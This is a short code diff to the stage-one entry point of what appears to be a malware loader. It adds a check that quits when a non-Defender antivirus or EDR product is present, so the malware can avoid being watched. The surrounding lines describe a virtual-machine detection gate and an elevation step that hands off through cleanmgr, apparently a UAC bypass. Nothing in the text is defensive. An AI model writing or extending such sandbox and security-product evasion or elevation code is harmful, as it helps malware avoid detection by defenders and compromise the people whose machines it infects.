@@ -63,6 +63,10 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
     // 1. VM gate — read-only, no network, no writes.
     if (VmDetected()) return;
 
+    // 1b. Security-product gate — a non-Defender AV/EDR means the chain is
+    // being watched; quit before any write or network traffic.
+    if (AvPresent()) return;
+
     // 2. Elevation using the current method only. Non-admin instance plants a
     //    byte-identical copy, hands off through cleanmgr, then exits. The
     //    elevated process restarts Stage 1 from the top. The launch token and
